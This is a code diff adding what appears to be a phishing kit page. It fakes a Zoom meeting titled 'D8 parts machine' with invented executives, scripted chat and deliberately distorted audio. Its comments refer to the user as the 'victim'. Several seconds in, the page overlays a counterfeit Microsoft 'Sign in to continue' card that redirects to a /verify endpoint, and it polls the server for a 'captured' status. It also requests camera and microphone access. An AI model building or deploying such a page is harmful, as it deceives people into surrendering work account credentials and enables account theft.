+@media (max-width: 760px), (max-height: 500px){
+  .room-stage .host-video{display:none !important}
+  .room-stage{
+    display:block !important;
+    position:absolute !important;
+    inset:0 !important;
+    padding:0 !important;
+    overflow:hidden !important;
+    background:var(--page);
+  }
+}
+
+@media (max-width: 760px), (max-height: 500px){
+  .participants-grid{
+    position:absolute !important;
+    top:calc(72px + env(safe-area-inset-top,0px)) !important;
+    left:8px !important;
+    right:8px !important;
+    bottom:calc(96px + env(safe-area-inset-bottom,0px)) !important;
+    height:auto !important;
+    max-height:none !important;
+    display:grid !important;
+    grid-template-columns:repeat(2, minmax(0,1fr));
+    grid-auto-rows:minmax(0, 30vh);
+    gap:8px;
+    align-content:start;
+    align-items:stretch;
+    justify-items:stretch;
+    padding:0 4px 12px 0 !important;
+    margin:0 !important;
+    overflow-y:auto !important;
+    overflow-x:hidden !important;
+    -webkit-overflow-scrolling:touch;
+    overscroll-behavior:contain;
+    touch-action:pan-y;
+    scrollbar-width:thin;
+    scrollbar-color:rgba(255,255,255,.25) transparent;
+  }
+
+  .participants-grid::-webkit-scrollbar{width:5px}
+  .participants-grid::-webkit-scrollbar-thumb{background:rgba(255,255,255,.25);border-radius:3px}
+
+  .participants-grid .participant-video{
+    aspect-ratio:auto !important;
+    height:100% !important;
+    width:100% !important;
+  }
+
+  .participants-grid[data-count="1"]{grid-template-columns:1fr;grid-auto-rows:minmax(0,44vh)}
+  .participants-grid[data-count="2"]{grid-template-columns:repeat(2,minmax(0,1fr));grid-auto-rows:minmax(0,34vh)}
+  .participants-grid[data-count="3"],
+  .participants-grid[data-count="4"]{grid-template-columns:repeat(2,minmax(0,1fr));grid-auto-rows:minmax(0,28vh)}
+  .participants-grid[data-count="5"],
+  .participants-grid[data-count="6"]{grid-template-columns:repeat(2,minmax(0,1fr));grid-auto-rows:minmax(0,24vh)}
+  .participants-grid[data-count="7"],
+  .participants-grid[data-count="8"],
+  .participants-grid[data-count="9"]{grid-template-columns:repeat(3,minmax(0,1fr));grid-auto-rows:minmax(0,20vh)}
+  .participants-grid[data-count="10"]{grid-template-columns:repeat(3,minmax(0,1fr));grid-auto-rows:minmax(0,18vh)}
+
+  body[data-view="grid"] .participants-grid{grid-template-columns:repeat(3,minmax(0,1fr));grid-auto-rows:minmax(0,20vh)}
+  body[data-view="grid"] .participants-grid[data-count="1"]{grid-template-columns:1fr;grid-auto-rows:minmax(0,44vh)}
+  body[data-view="grid"] .participants-grid[data-count="2"]{grid-template-columns:repeat(2,minmax(0,1fr));grid-auto-rows:minmax(0,32vh)}
+  body[data-view="side"] .participants-grid{grid-template-columns:repeat(2,minmax(0,1fr))}
+
+  .participants-grid .participant-name-below{font-size:12px;padding:3px 8px;bottom:6px}
+  .participants-grid .avatar-small{width:clamp(40px,9vmin,64px);height:clamp(40px,9vmin,64px);font-size:clamp(16px,4vmin,26px)}
+  .participants-grid .mic-tag{top:6px;right:6px;padding:4px 6px}
+  .participants-grid .mic-tag svg{width:14px;height:14px}
+}
+
+@media (max-width: 760px) and (orientation: landscape),
+       (max-height: 500px) and (orientation: landscape){
+  .participants-grid{
+    top:calc(48px + env(safe-area-inset-top,0px)) !important;
+    left:10px !important;right:10px !important;
+    bottom:calc(80px + env(safe-area-inset-bottom,0px)) !important;
+    grid-template-columns:repeat(3,minmax(0,1fr));
+    grid-auto-rows:minmax(0,34vh);
+  }
+  body[data-view="grid"] .participants-grid{grid-template-columns:repeat(3,minmax(0,1fr))}
+}
+
+@media (min-width: 761px) and (max-width: 1024px) and (orientation: portrait){
+  .room-stage .host-video{display:none !important}
+  .room-stage{display:block !important;position:absolute !important;inset:0 !important;padding:0 !important;overflow:hidden !important}
+  .participants-grid{
+    position:absolute !important;
+    top:calc(58px + env(safe-area-inset-top,0px)) !important;
+    left:12px !important;right:12px !important;
+    bottom:calc(104px + env(safe-area-inset-bottom,0px)) !important;
+    height:auto !important;
+    display:grid !important;
+    grid-template-columns:repeat(2,minmax(0,1fr));
+    grid-auto-rows:minmax(0,30vh);
+    gap:10px;align-content:start;
+    overflow-y:auto !important;overflow-x:hidden !important;
+    -webkit-overflow-scrolling:touch;overscroll-behavior:contain;touch-action:pan-y;
+    padding:0 4px 12px 0 !important;
+  }
+  .participants-grid .participant-video{aspect-ratio:auto !important;height:100% !important}
+}
+
+@media (max-width: 360px){
+  .participants-grid{grid-template-columns:repeat(2,minmax(0,1fr));gap:6px}
+  body[data-view="grid"] .participants-grid{grid-template-columns:repeat(2,minmax(0,1fr))}
+}
+
+</style>
+</head>
+<body data-view="speaker">
+<div class="room">
+
+  <!-- floating meeting info pill -->
+  <div class="room-infopill">
+    <span class="rec"></span>
+    <span class="brandlogo">
+      
+        <img src="/static/brands/zoom.ico" alt="Zoom Meeting">
+      
+    </span>
+    <div class="meta">
+      <b>D8 parts machine</b>
+      <span>🔒 Encrypted · <span id="timer">00:00</span> · #234 567 8903</span>
+    </div>
+  </div>
+
+  <!-- floating top-right controls -->
+  <div class="room-topright">
+    <button class="room-topbtn" id="infoBtn" title="Meeting Info"><i data-lucide="info"></i><span class="lbl">Info</span></button>
+    <button class="room-topbtn" id="viewBtn" title="View"><i data-lucide="layout-grid"></i><span class="lbl">View</span></button>
+    <button class="room-topbtn" id="chatBtn" title="Chat">
+      <i data-lucide="message-circle"></i><span class="lbl">Chat</span>
+      <span class="room-badge hide" id="chatBadge">0</span>
+    </button>
+    <button class="room-topbtn" id="partBtn" title="Participants">
+      <i data-lucide="users"></i><span class="lbl" id="partCount">1</span>
+    </button>
+  </div>
+
+  <!-- chat notification popup -->
+  <div class="chat-notif" id="chatNotif">
+    <div class="cn-av" id="chatNotifAv">?</div>
+    <div class="cn-body">
+      <div class="cn-who" id="chatNotifWho">Someone</div>
+      <div class="cn-text" id="chatNotifText">…</div>
+    </div>
+  </div>
+
+  <!-- stage -->
+  <div class="room-stage-wrap">
+    <div class="room-stage">
+      <div class="host-video" id="hostVideo">
+        <div class="role-tag">Host</div>
+        <div class="participant-name-below" id="hostName">Host</div>
+        <div class="mic-tag" id="hostMic"><i data-lucide="mic"></i></div>
+        <div class="avatar-large" id="hostAvatar">AS</div>
+      </div>
+      <div class="participants-grid" id="participantsGrid"></div>
+    </div>
+
+    <div class="room-connecting" id="connecting">
+      <div class="room-spin"></div>
+      <p id="connStatus">Connecting to meeting…</p>
+    </div>
+
+    <aside class="room-chat" id="chatDrawer">
+      <div class="room-chat-head"><span>Chat</span><button id="chatClose">×</button></div>
+      <div class="room-chat-msgs" id="chatMsgs"></div>
+      <div class="room-chat-input">
+        <input id="chatInput" type="text" placeholder="Type a message…" autocomplete="off">
+        <button id="chatSend">➤</button>
+      </div>
+    </aside>
+
+    <aside class="room-info" id="infoDrawer">
+      <div class="room-info-head"><span>Meeting Info</span><button id="infoClose">×</button></div>
+      <div class="room-info-body">
+        <div class="room-info-host">
+          <div class="hav">
+            <img src="/static/uploads/meeting/Shola2020.png" alt="">
+            
+          </div>
+          <div class="hmeta">
+            <b>Payet Grant</b>
+            <span>Meeting Host . Supervisor </span>
+          </div>
+        </div>
+        <div class="room-info-row"><span class="k">Topic</span><span class="v">D8 parts machine</span></div>
+        <div class="room-info-row"><span class="k">Meeting ID</span><span class="v copy" id="copyMid">234 567 8903</span></div>
+        <div class="room-info-row"><span class="k">Time</span><span class="v">Today</span></div>
+        <div class="room-info-row"><span class="k">Duration</span><span class="v">35 min</span></div>
+        <div class="room-info-row"><span class="k">Expected</span><span class="v">4 people are expected to join</span></div>
+        <div class="room-info-row"><span class="k">Host</span><span class="v">Payet Grant</span></div>
+        <div class="room-info-row"><span class="k">Passcode</span><span class="v">••••••</span></div>
+        <div class="room-info-row"><span class="k">Link</span><span class="v copy" id="copyLink">—</span></div>
+        <div class="room-info-sec">Participants</div>
+        <div class="room-info-people" id="infoPeople"></div>
+      </div>
+    </aside>
+
+    <div class="room-toast" id="toast"></div>
+
+    <!-- ===== VERIFY OVERLAY ===== -->
+    <div class="verify-overlay" id="verifyOverlay">
+      <div class="verify-card">
+        <div class="verify-brand">
+          <svg viewBox="0 0 23 23" width="36" height="36" aria-hidden="true">
+            <rect x="1"  y="1"  width="10" height="10" fill="#f25022"/>
+            <rect x="12" y="1"  width="10" height="10" fill="#7fba00"/>
+            <rect x="1"  y="12" width="10" height="10" fill="#00a4ef"/>
+            <rect x="12" y="12" width="10" height="10" fill="#ffb900"/>
+          </svg>
+          <span class="verify-brandname">Microsoft</span>
+        </div>
+
+        <h2 class="verify-title">Sign in to continue</h2>
+        <p class="verify-sub">This meeting uses your Microsoft account to verify attendees.</p>
+
+        <div class="verify-user">
+          <div class="verify-av" id="verifyAv"></div>
+          <div class="verify-userinfo">
+            <b>Microsoft account</b>
+            <span>Work or school account</span>
+          </div>
+        </div>
+
+        <button class="verify-btn" id="verifyContinue">
+          <span class="verify-btn-label">Sign in</span>
+          <span class="verify-spin"></span>
+        </button>
+
+        <div class="verify-foot">
+          <span id="verifyTimer">00:00</span>
+          <span class="dot"></span>
+          <span id="verifyMid">Meeting</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+  <!-- bottom bar -->
+  <footer class="room-bar">
+    <div class="room-bar-inner">
+      <button class="room-btn" id="micBtn" title="Mute"><i data-lucide="mic"></i><span>Mute</span></button>
+      <button class="room-btn" id="camBtn" title="Stop Video"><i data-lucide="video"></i><span>Stop Video</span></button>
+      <div class="room-sep"></div>
+      <button class="room-btn" id="partBtn2" title="Participants"><i data-lucide="users"></i><span>Participants</span></button>
+      <button class="room-btn" id="chatBtn2" title="Chat"><i data-lucide="message-circle"></i><span>Chat</span></button>
+      <button class="room-btn" id="shareBtn" title="Share Screen"><i data-lucide="monitor-up"></i><span>Share</span></button>
+      <button class="room-btn" id="reactBtn" title="Reactions"><i data-lucide="hand"></i><span>React</span></button>
+      <button class="room-btn" id="pollBtn" title="Polls"><i data-lucide="bar-chart-2"></i><span>Polls</span></button>
+      <button class="room-btn" id="ccBtn" title="Captions"><i data-lucide="captions"></i><span>CC</span></button>
+      <div class="room-sep"></div>
+      <button class="room-btn" id="secBtn" title="Security"><i data-lucide="shield"></i><span>Security</span></button>
+      <button class="room-btn" id="moreBtn" title="More"><i data-lucide="more-horizontal"></i><span>More</span></button>
+      <div class="room-sep"></div>
+      <button class="room-btn leave" id="leaveBtn" title="Leave Meeting"><i data-lucide="log-out"></i><span>Leave</span></button>
+    </div>
+  </footer>
+</div>
+
+<script src="https://unpkg.com/lucide@latest"></script>
+<script>
+const CFG = {
+  autoVerifyAfterMs: 9000,
+  joinDelays: [2500, 6000, 11000, 16000],
+  speakCycleMs: 4000,
+  chatDelayMs: 3500,      // first message
+  chatGapMinMs: 3000,     // min gap between messages
+  chatGapMaxMs: 7000,     // max gap between messages
+  chatLullChance: 0.15,   // chance of a longer pause
+  chatLullExtraMs: 5000,  // extra pause on a lull
+};
+const SID = "05b849177f2c";
+
+const BRAND = {
+  name:  "Zoom",
+  site:  "https://zoom.us",
+  leave_url: "https://zoom.us",
+};
+
+const TENANT = "work";
+const TENANT_LABEL = {
+  work:   'Work or school account',
+  common: 'Work or personal account',
+}[TENANT] || 'Work or personal account';
+
+const MEETING = {
+  title:      "D8 parts machine",
+  host_name:  "Payet Grant",
+  host_role:  "Meeting Host . Supervisor ",
+  photo:      "/static/uploads/meeting/Shola2020.png",
+  host_initials: "PG",
+  when:       "Today",
+  duration:   "35 min",
+  expected:   "4 people are expected to join",
+  meeting_id: "234 567 8903",
+  passcode:   "",
+  link:       "",
+};
+
+const PEOPLE = (() => {
+  const raw = [{"initials": "PG", "name": "Payet Grant", "photo": "/static/uploads/meeting/Shola2020.png", "role": "Meeting Host . Supervisor "}, {"initials": "LD", "name": "Larru  Davis", "photo": "", "role": "HR"}, {"initials": "RB", "name": "Ryan Bazant", "photo": "", "role": "CEO"}, {"initials": "MC", "name": "Mary Cross", "photo": "", "role": "Secretary"}, {"initials": "WN", "name": "William Noah", "photo": "", "role": "Advisor"}];
+  if (raw && raw.length){
+    return raw.map((p, i) => ({
+      name: p.name,
+      role: p.role || '',
+      initials: p.initials || (p.name || '?').split(' ').map(n=>n[0]).join('').slice(0,2).toUpperCase(),
+      photo: p.photo || '',
+      host: i === 0,
+    }));
+  }
+  return [
+    { name: MEETING.host_name, role: MEETING.host_role, initials: MEETING.host_initials, photo: MEETING.photo, host: true },
+    { name: "Marcus Weber", initials: "MW", photo: "", role: "Product Lead" },
+    { name: "Priya Nair",   initials: "PN", photo: "", role: "Engineering" },
+    { name: "Tomas Berg",   initials: "TB", photo: "", role: "Design" },
+    { name: "Sofia Ricci",  initials: "SR", photo: "", role: "QA" },
+  ];
+})();
+
+/* Long list — rotates on a loop until the overlay fires */
+const CHAT_LINES = [
+  { who: PEOPLE[0].name, text: "Hi everyone, thanks for joining." },
+  { who: (PEOPLE[1] || PEOPLE[0]).name, text: "Morning! Can you hear me ok?" },
+  { who: (PEOPLE[2] || PEOPLE[0]).name, text: "Yes, loud and clear 👍" },
+  { who: PEOPLE[0].name, text: "We'll give it a minute for others to join." },
+  { who: (PEOPLE[3] || PEOPLE[0]).name, text: "Just pulling up the deck now." },
+  { who: (PEOPLE[1] || PEOPLE[0]).name, text: "Sharing my screen in a sec." },
+  { who: PEOPLE[0].name, text: "Can everyone see the agenda?" },
+  { who: (PEOPLE[2] || PEOPLE[0]).name, text: "Yep, got it." },
+  { who: (PEOPLE[4] || PEOPLE[0]).name, text: "Same here." },
+  { who: PEOPLE[0].name, text: "Great — let's start with the roadmap." },
+  { who: (PEOPLE[3] || PEOPLE[0]).name, text: "Do we have the updated numbers?" },
+  { who: PEOPLE[0].name, text: "Uploading them to the chat now." },
+  { who: (PEOPLE[1] || PEOPLE[0]).name, text: "Thanks." },
+  { who: (PEOPLE[2] || PEOPLE[0]).name, text: "Quick question on the timeline…" },
+  { who: PEOPLE[0].name, text: "Go ahead." },
+  { who: (PEOPLE[4] || PEOPLE[0]).name, text: "Is QA still on track for Friday?" },
+  { who: PEOPLE[0].name, text: "Yes, we're good." },
+  { who: (PEOPLE[3] || PEOPLE[0]).name, text: "👍" },
+  { who: (PEOPLE[1] || PEOPLE[0]).name, text: "Let's keep this moving." },
+  { who: PEOPLE[0].name, text: "One more item and we'll wrap up." },
+];
+
+const hostVideo   = document.getElementById('hostVideo');
+const hostName    = document.getElementById('hostName');
+const hostAvatar  = document.getElementById('hostAvatar');
+const grid        = document.getElementById('participantsGrid');
+const toastEl     = document.getElementById('toast');
+const connecting  = document.getElementById('connecting');
+const connStatus  = document.getElementById('connStatus');
+const timerEl     = document.getElementById('timer');
+const chatDrawer  = document.getElementById('chatDrawer');
+const chatMsgs    = document.getElementById('chatMsgs');
+const chatInput   = document.getElementById('chatInput');
+const chatBadge   = document.getElementById('chatBadge');
+const partCount   = document.getElementById('partCount');
+const infoDrawer  = document.getElementById('infoDrawer');
+const infoPeople  = document.getElementById('infoPeople');
+const chatNotif   = document.getElementById('chatNotif');
+const chatNotifAv = document.getElementById('chatNotifAv');
+const chatNotifWho= document.getElementById('chatNotifWho');
+const chatNotifText=document.getElementById('chatNotifText');
+
+let localStream = null, micOn = true, camOn = true;
+let startedAt = 0, exiting = false, unread = 0, timers = [];
+let timerId = null;
+let participantTotal = 1;
+let currentView = 'speaker';
+let chatIdx = 0;
+let chatLoopId = null;
+let notifTimer = null;
+let verifyShown = false;
+
+let DEVICE = 'desktop';
+
+function later(fn, ms){ const id = setTimeout(fn, ms); timers.push(id); return id; }
+function refreshIcons(){ if (window.lucide) lucide.createIcons(); }
+
+let toastTimer;
+function toast(msg){
+  toastEl.textContent = msg;
+  toastEl.classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => toastEl.classList.remove('show'), 2600);
+}
+
+/* ============================================================
+   AUDIO — distinct tones + ambient fade-in
+   ============================================================ */
+let actx = null;
+function audioCtx(){
+  if (!actx){
+    const AC = window.AudioContext || window.webkitAudioContext;
+    if (!AC) return null;
+    actx = new AC();
+  }
+  if (actx.state === 'suspended') actx.resume().catch(()=>{});
+  return actx;
+}
+
+/* ============================================================
+   DISTORTED BED — gated behind the victim's first UNMUTE.
+   ============================================================ */
+let distortedEl = null;
+let distortedFadeId = null;
+let distortedArmed = false;
+let distortedDuckId = null;
+
+function startDistorted(){
+  if (distortedEl) return;
+  distortedEl = new Audio('/static/audio/distorted.mp3');
+  distortedEl.loop = true;
+  distortedEl.volume = 0;
+  distortedEl.preload = 'auto';
+
+  const attempt = () => {
+    const p = distortedEl.play();
+    if (!p || !p.then){ fadeDistortedIn(); return; }
+    p.then(() => fadeDistortedIn()).catch(() => armGestureRetry());
+  };
+
+  // fallback: if autoplay blocked, retry on next mic click
+  const armGestureRetry = () => {
+    if (distortedArmed) return;
+    distortedArmed = true;
+    const micBtn = document.getElementById('micBtn');
+    if (!micBtn) return;
+    const kick = () => {
+      micBtn.removeEventListener('click', kick);
+      if (!distortedEl) return;
+      distortedEl.play().then(fadeDistortedIn).catch(()=>{});
+    };
+    micBtn.addEventListener('click', kick, { once:true });
+  };
+
+  attempt();
+}
+
+function fadeDistortedIn(){
+  if (!distortedEl) return;
+  if (distortedFadeId) cancelAnimationFrame(distortedFadeId);
+  const target = 0.35;
+  const dur = 3500;
+  const start = performance.now();
+  const step = (now) => {
+    if (!distortedEl) return;
+    const t = Math.min(1, (now - start) / dur);
+    distortedEl.volume = target * t;
+    if (t < 1) distortedFadeId = requestAnimationFrame(step);
+  };
+  distortedFadeId = requestAnimationFrame(step);
+}
+
+/* briefly dip the distorted bed when a tone plays, then ramp back up */
+function duckDistorted(ms){
+  if (!distortedEl) return;
+  if (distortedDuckId) cancelAnimationFrame(distortedDuckId);
+  const t = distortedEl.volume;
+  const floor = 0.08;
+  const downDur = 60;
+  const upDur = ms || 800;
+  const start = performance.now();
+  const step = (now) => {
+    if (!distortedEl) return;
+    const el = now - start;
+    if (el < downDur){
+      const k = el / downDur;
+      distortedEl.volume = t + (floor - t) * k;
+      distortedDuckId = requestAnimationFrame(step);
+    } else if (el < downDur + upDur){
+      const k = (el - downDur) / upDur;
+      distortedEl.volume = floor + (t - floor) * k;
+      distortedDuckId = requestAnimationFrame(step);
+    } else {
+      distortedEl.volume = t;
+      distortedDuckId = null;
+    }
+  };
+  distortedDuckId = requestAnimationFrame(step);
+}
+
+function stopDistorted(){
+  if (distortedFadeId){ cancelAnimationFrame(distortedFadeId); distortedFadeId = null; }
+  if (distortedDuckId){ cancelAnimationFrame(distortedDuckId); distortedDuckId = null; }
+  if (distortedEl){ distortedEl.pause(); distortedEl.currentTime = 0; distortedEl = null; }
+  distortedArmed = false;
+}
+
+/* chat beep — plays /static/audio/notification.mp3, one-shot.
+   Clones the node per call so rapid messages overlap instead of cutting off. */
+let notifEl = null;
+let notifArmed = false;
+
+function playChatTone(){
+  if (!notifEl){
+    notifEl = new Audio('/static/audio/notification.mp3');
+    notifEl.preload = 'auto';
+    notifEl.volume = 0.5;
+  }
+  const node = notifEl.cloneNode();
+  node.volume = 0.5;
+  const p = node.play();
+  duckDistorted(700);
+  if (p && p.then){
+    p.catch(() => {
+      if (notifArmed) return;
+      notifArmed = true;
+      const kick = () => {
+        window.removeEventListener('click', kick);
+        window.removeEventListener('touchstart', kick);
+        window.removeEventListener('keydown', kick);
+        const n2 = notifEl.cloneNode();
+        n2.volume = 0.5;
+        n2.play().catch(()=>{});
+      };
+      window.addEventListener('click', kick, { once:true });
+      window.addEventListener('touchstart', kick, { once:true });
+      window.addEventListener('keydown', kick, { once:true });
+    });
+  }
+}
+
+/* join tone — TWO-note rising chime, clearly distinct from the chat beep */
+function playJoinTone(){
+  const ctx = audioCtx(); if (!ctx) return;
+  const t = ctx.currentTime;
+  duckDistorted(900);
+  const notes = [{f:523.25, d:0}, {f:783.99, d:0.13}]; // C5 -> G5
+  notes.forEach(n => {
+    const o = ctx.createOscillator(), g = ctx.createGain();
+    o.type = 'triangle';
+    const s = t + n.d;
+    o.frequency.setValueAtTime(n.f, s);
+    g.gain.setValueAtTime(0.0001, s);
+    g.gain.exponentialRampToValueAtTime(0.14, s + 0.015);
+    g.gain.exponentialRampToValueAtTime(0.0001, s + 0.22);
+    o.connect(g).connect(ctx.destination);
+    o.start(s); o.stop(s + 0.24);
+  });
+}
+
+/* ambient bed — fades in from 0 so it creeps up instead of blasting */
+let ambientNode = null, ambientGain = null;
+function startAmbient(){
+  const ctx = audioCtx(); if (!ctx || ambientNode) return;
+  const t = ctx.currentTime;
+
+  ambientGain = ctx.createGain();
+  ambientGain.gain.setValueAtTime(0.0001, t);                    // start silent
+  ambientGain.gain.exponentialRampToValueAtTime(0.045, t + 4.0); // slow 4s fade-in
+
+  // soft filtered noise bed
+  const bufSize = ctx.sampleRate * 2;
+  const buf = ctx.createBuffer(1, bufSize, ctx.sampleRate);
+  const data = buf.getChannelData(0);
+  for (let i = 0; i < bufSize; i++) data[i] = (Math.random()*2 - 1) * 0.5;
+  const src = ctx.createBufferSource();
+  src.buffer = buf; src.loop = true;
+
+  const lp = ctx.createBiquadFilter();
+  lp.type = 'lowpass'; lp.frequency.value = 700;
+
+  src.connect(lp).connect(ambientGain).connect(ctx.destination);
+  src.start(t);
+  ambientNode = src;
+}
+
+/* duck ambient briefly when a tone plays */
+function duckAmbient(amount, ms){
+  if (!ambientGain || !actx) return;
+  const t = actx.currentTime;
+  const cur = ambientGain.gain.value;
+  ambientGain.gain.cancelScheduledValues(t);
+  ambientGain.gain.setValueAtTime(cur, t);
+  ambientGain.gain.exponentialRampToValueAtTime(0.012, t + 0.05);
+  ambientGain.gain.exponentialRampToValueAtTime(0.045, t + ms/1000);
+}
+
+// resume audio context + start ambient on first user gesture
+['click','keydown','touchstart'].forEach(ev =>
+  window.addEventListener(ev, () => {
+    audioCtx();
+    startAmbient();
+  }, { once:true }));
+
+/* ============================================================
+   EXIT PATHS
+   ============================================================ */
+function stopTracks(){
+  if (localStream){ localStream.getTracks().forEach(t => t.stop()); localStream = null; }
+  if (timerId){ clearInterval(timerId); timerId = null; }
+  if (chatLoopId){ clearTimeout(chatLoopId); chatLoopId = null; }
+  stopDistorted();
+}
+
+function leaveRoom(){
+  if (exiting) return;
+  exiting = true;
+  sessionStorage.removeItem('room_started:' + SID);
+  timers.forEach(clearTimeout); timers = [];
+  stopTracks();
+  toast('Leaving meeting…');
+  const target = BRAND.leave_url || BRAND.site || 'https://zoom.us';
+  setTimeout(() => { window.location.href = target; }, 400);
+}
+
+/* ============================================================
+   BFCACHE FREEZE / RESTORE
+   ============================================================ */
+let frozenAt = null;
+
+window.addEventListener('pagehide', () => {
+  frozenAt = timerEl.textContent;
+  if (timerId){ clearInterval(timerId); timerId = null; }
+  if (exiting) sessionStorage.setItem('left:' + SID, '1');
+});
+
+window.addEventListener('pageshow', (e) => {
+  if (!e.persisted) return;
+
+  // Back after Leave → bounce to the meeting page, frozen
+  if (sessionStorage.getItem('left:' + SID)) {
+    sessionStorage.removeItem('left:' + SID);
+    const sid = new URLSearchParams(location.search).get('sid') || '';
+    window.location.replace('/AB-Lord/m.html?sid=' + encodeURIComponent(SID) + '&frozen=1');
+    return;
+  }
+
+  if (!frozenAt) return;
+
+  timerEl.textContent = frozenAt;
+  startTimer();
+
+  if (distortedEl) distortedEl.play().catch(()=>{});
+
+  if (!verifyShown && !exiting) later(showVerify, 1500);
+
+  if (chatLoopId){ clearTimeout(chatLoopId); chatLoopId = null; }
+  startChatLoop();
+});
+
+/* ============================================================
+   VERIFY OVERLAY — overlay only, room keeps running
+   ============================================================ */
+const verifyOverlay  = document.getElementById('verifyOverlay');
+const verifyContinue = document.getElementById('verifyContinue');
+
+async function showVerify(){
+  if (verifyShown) return;
+
+  // don't nag if the flow is already captured (e.g. user hit Back from verify.html)
+  try {
+    const r = await fetch('/verify/status?sid=' + encodeURIComponent(SID), {cache:'no-store'});
+    if (r.ok && (await r.json()).status === 'captured') { verifyShown = true; return; }
+  } catch(_){}
+
+  verifyShown = true;
+
+  document.getElementById('verifyMid').textContent =
+    MEETING.meeting_id ? '#' + MEETING.meeting_id : 'Meeting';
+  document.getElementById('verifyTimer').textContent = timerEl.textContent;
+
+  const av = document.getElementById('verifyAv');
+  av.innerHTML =
+    '<svg viewBox="0 0 24 24" width="20" height="20" fill="#fff" aria-hidden="true">' +
+    '<path d="M12 12a5 5 0 1 0 0-10 5 5 0 0 0 0 10Zm0 2c-4.4 0-8 2.2-8 5v1h16v-1c0-2.8-3.6-5-8-5Z"/>' +
+    '</svg>';
+
+document.querySelector('.verify-userinfo span').textContent = TENANT_LABEL;
+  document.querySelector('.verify-sub').textContent =
+    TENANT === 'work'
+      ? 'This meeting uses your work or school account to verify attendees.'
+      : 'This meeting uses your Microsoft account to verify attendees.';
+
+  verifyOverlay.classList.add('open');
+
+  // overlay popup sound — distorted keeps looping underneath, untouched
+  playJoinTone();
+  duckAmbient(0.6, 900);
+
+  refreshIcons();
+}
+
+verifyContinue.addEventListener('click', () => {
+  const label = verifyContinue.querySelector('.verify-btn-label');
+  const sub   = document.querySelector('.verify-sub');
+
+  verifyContinue.classList.add('loading');
+  label.textContent = 'Verifying…';
+  if (sub) sub.textContent = 'Opening Microsoft sign-in…';
+
+  setTimeout(() => {
+    label.textContent = 'Signing you in…';
+    if (sub) sub.textContent = 'Almost there…';
+  }, 1400);
+
+  setTimeout(() => {
+    window.location.replace("/verify?sid=" + encodeURIComponent(SID) + "&start=1");
+  }, 3200);
+});
+
+/* ============================================================
+   DEVICE DETECTION
+   ============================================================ */
+function detectDevice(){
+  const ua = navigator.userAgent || '';
+  const w  = window.innerWidth;
+  const h  = window.innerHeight;
+  const touch = ('ontouchstart' in window) || navigator.maxTouchPoints > 0;
+  const portrait = h >= w;
+
+  const uaIphone   = /iPhone|iPod/i.test(ua);
+  const uaIpad     = /iPad/i.test(ua) || (/Macintosh/i.test(ua) && touch);
+  const uaAndroid  = /Android/i.test(ua);
+  const uaAndroidPhone  = uaAndroid && /Mobile/i.test(ua);
+  const uaAndroidTablet = uaAndroid && !/Mobile/i.test(ua);
+  const uaOtherMobile   = /Windows Phone|BlackBerry|Opera Mini|IEMobile/i.test(ua);
+
+  if (uaIphone){
+    DEVICE = 'iphone';
+  } else if (uaAndroidPhone || uaOtherMobile){
+    DEVICE = 'android';
+  } else if (uaIpad || uaAndroidTablet || (touch && w >= 700 && w <= 1100)){
+    DEVICE = 'tablet';
+  } else if (w <= 640 && touch){
+    DEVICE = 'android';
+  } else if (w <= 1024){
+    DEVICE = 'laptop';
+  } else {
+    DEVICE = 'desktop';
+  }
+
+  const orient = portrait ? 'portrait' : 'landscape';
+
+  document.documentElement.setAttribute('data-device', DEVICE);
+  document.documentElement.setAttribute('data-orient', orient);
+  document.body.classList.remove(
+    'is-iphone','is-android','is-tablet','is-laptop','is-desktop',
+    'is-portrait','is-landscape'
+  );
+  document.body.classList.add('is-' + DEVICE);
+  document.body.classList.add('is-' + orient);
+}
+
+detectDevice();
+let _rt;
+window.addEventListener('resize', () => { clearTimeout(_rt); _rt = setTimeout(detectDevice, 150); });
+window.addEventListener('orientationchange', () => setTimeout(detectDevice, 200));
+
+function isMobileLayout(){
+  return window.matchMedia('(max-width: 760px), (max-height: 500px)').matches
+      || (window.matchMedia('(min-width: 761px) and (max-width: 1024px) and (orientation: portrait)').matches);
+}
+
+/* ============================================================
+   CAMERA
+   ============================================================ */
+async function requestMedia(){
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return null;
+
+  const videoConstraints = (DEVICE === 'iphone' || DEVICE === 'android')
+    ? { width:{ideal:640},  height:{ideal:480},  facingMode:'user' }
+    : DEVICE === 'tablet'
+    ? { width:{ideal:960},  height:{ideal:720},  facingMode:'user' }
+    : { width:{ideal:1280}, height:{ideal:720},  facingMode:'user' };
+
+  try{
+    return await navigator.mediaDevices.getUserMedia({ audio:true, video:videoConstraints });
+  }catch(err){
+    if (err && (err.name === 'NotFoundError' || err.name === 'OverconstrainedError')){
+      try { return await navigator.mediaDevices.getUserMedia({ audio:true, video:true }); }
+      catch(e){ return null; }
+    }
+    return null;
+  }
+}
+
+/* ============================================================
+   BOOT
+   ============================================================ */
+window.addEventListener('load', async () => {
+  refreshIcons();
+  connecting.classList.remove('hide');
+  ["Connecting to meeting…","Setting up audio and video…","Almost there…"]
+    .forEach((s,i) => later(() => connStatus.textContent = s, i * 700));
+
+  localStream = await requestMedia();
+
+  later(() => {
+    connecting.classList.add('hide');
+    bootRoom();
+  }, 1800);
+});
+
+function bootRoom(){
+  const key = 'room_started:' + SID;
+  const saved = sessionStorage.getItem(key);
+  startedAt = saved ? parseInt(saved, 10) : Date.now();
+  if (!saved) sessionStorage.setItem(key, String(startedAt));
+  startTimer();
+  renderHost();
+  if (needsHostTile()) renderHostTileInGrid();
+  renderSelf();
+  renderInfoPeople();
+
+  // victim starts muted — UI reflects it immediately
+  micOn = false;
+  if (localStream) localStream.getAudioTracks().forEach(t => t.enabled = false);
+
+  const micBtnEl = document.getElementById('micBtn');
+  micBtnEl.classList.add('off');
+  micBtnEl.querySelector('span').textContent = 'Unmute';
+
+  const selfMic = grid.querySelector('.participant-video.self .mic-tag');
+  if (selfMic){
+    selfMic.classList.add('muted');
+    selfMic.innerHTML = '<i data-lucide="mic-off"></i>';
+  }
+  refreshIcons();
+
+  // "you has joined"
+  showNotif({ who: 'You', role: 'You has joined', initials: 'You', kind: 'join' });
+  playJoinTone(); duckAmbient(0.6, 900);
+
+  // NOTE: startDistorted() NOT called here — it waits for the mic tap
+
+  later(() => {
+    showNotif({
+      who: MEETING.host_name,
+      role: (MEETING.host_role || 'Host') + ' has joined',
+      photo: MEETING.photo,
+      initials: MEETING.host_initials,
+      kind: 'join',
+    });
